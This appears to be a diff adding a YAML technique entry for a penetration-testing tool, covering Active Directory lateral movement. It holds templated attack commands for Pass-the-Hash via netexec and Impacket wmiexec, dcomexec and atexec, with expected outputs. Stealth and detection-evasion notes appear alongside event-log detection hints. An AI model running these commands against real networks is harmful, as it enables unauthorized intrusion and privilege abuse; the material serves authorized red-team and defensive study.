@@ -1,0 +1,100 @@
+id: lateral-movement
+title: Active Directory Lateral Movement & Execution
+category: ad
+description: Methods and tools for moving laterally across Windows domain workstations and servers using PsExec, WMI, WinRM, Pass-the-Hash, Overpass-the-Hash, DCOM, and Scheduled Tasks.
+triggers:
+  ports:
+    - 135
+    - 445
+    - 5985
+    - 5986
+tags:
+  - lateral-movement
+  - psexec
+  - wmi
+  - winrm
+  - pass-the-hash
+  - dcom
+  - impacket
+techniques:
+  - id: lateral-pass-the-hash-smb
+    title: Pass-the-Hash (PTH) SMB & WMI Execution
+    phase: exploitation
+    purpose: Execute commands or interactive shells remotely using an extracted NTLM hash without knowing the plaintext password.
+    commands:
+      - cmd: netexec smb {{TARGET}} -u '{{USERNAME}}' -H '{{HASH}}' -d '{{DOMAIN|corp.local}}' -x 'whoami /priv'
+    expectedOutput:
+      - '[+] corp.local\\{{USERNAME}}:*** (Pwn3d!)'
+      - SeDebugPrivilege                Enabled
+    commonMistakes:
+      - Pass full LM:NTLM format (e.g. `aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0`) or just 32-char NT hash.
+    why: NTLM proves knowledge of the hash, not the password, so a looted NT hash drives SMB/WMI remote execution directly — no cracking required.
+    detection: Type-3 NTLM logons (4624) and admin-share/service activity from an unusual source host; repeated use across hosts flags spread.
+    references:
+      - https://wadcoms.github.io/
+    tags:
+      - ad
+      - lateral-movement
+      - pth
+  - id: lateral-wmiexec-interactive
+    title: WMI Execution via Impacket (Stealthy, No Service Created)
+    phase: exploitation
+    purpose: Execute commands stealthily over WMI (Port 135 & high RPC ports) without dropping binary services like PsExec.
+    commands:
+      - cmd: wmiexec.py '{{DOMAIN|corp.local}}/{{USERNAME}}:{{PASSWORD}}@{{TARGET}}'
+    expectedOutput:
+      - '[*] SMBv3.0 dialect used'
+      - '[*] Spawning semi-interactive shell'
+      - C:\>
+    commonMistakes:
+      - WMI requires TCP port 135 and dynamic RPC high ports (49152-65535) open on firewall.
+    why: WMI executes commands over DCOM/RPC without creating a service or dropping a binary, so it is quieter than PsExec while still giving remote execution with valid creds/hash.
+    detection: wmiprvse.exe spawning cmd/powershell children, plus DCOM/RPC traffic on 135 + high ports — a known fileless-execution pattern.
+    references:
+      - https://github.com/fortra/impacket
+    tags:
+      - ad
+      - lateral-movement
+      - wmi
+      - stealth
+  - id: lateral-dcom-exec
+    title: DCOM Remote Execution (MMC20.Application / ShellWindows)
+    phase: exploitation
+    purpose: Execute code via Distributed Component Object Model (DCOM) objects to bypass endpoint detection monitoring PsExec/Service creation.
+    commands:
+      - cmd: dcomexec.py '{{DOMAIN|corp.local}}/{{USERNAME}}:{{PASSWORD}}@{{TARGET}}' -object MMC20
+    expectedOutput:
+      - '[*] Connecting to DCOM...'
+      - '[*] Object MMC20 instantiated'
+      - C:\>
+    commonMistakes:
+      - Target must allow incoming DCOM requests and account must have administrative rights.
+    why: Certain DCOM objects (MMC20.Application, ShellWindows) expose methods that launch processes, giving code execution through a trusted COM path that service-creation monitoring misses.
+    detection: Office/MMC COM servers spawning shells and outbound DCOM activation on 135 — rare, high-signal when it occurs.
+    references:
+      - https://book.hacktricks.xyz/windows-hardening/active-directory-methodology/lateral-movement-dcom
+    tags:
+      - ad
+      - lateral-movement
+      - dcom
+      - stealth
+  - id: lateral-scheduled-tasks
+    title: Remote Scheduled Task Execution (Schtasks / Atexec)
+    phase: exploitation
+    purpose: Create and execute a one-time remote scheduled task to run an attacker payload or beacon with SYSTEM privileges.
+    commands:
+      - cmd: atexec.py '{{DOMAIN|corp.local}}/{{USERNAME}}:{{PASSWORD}}@{{TARGET}}' 'whoami'
+    expectedOutput:
+      - '[*] Attempting to connect to Task Scheduler...'
+      - '[*] Task created successfully'
+      - '[*] Task output: nt authority\system'
+    commonMistakes:
+      - Task Scheduler service must be running and clock synchronized.
+    why: The task scheduler runs payloads under a chosen account (often SYSTEM) on a remote host, giving reliable execution and a persistence foothold via standard admin RPC.
+    detection: Remote task creation (event 4698 / Security + Task Scheduler Operational log) via ATSVC/schtasks from another host.
+    references:
+      - https://wadcoms.github.io/
+    tags:
+      - ad
+      - lateral-movement
+      - execution
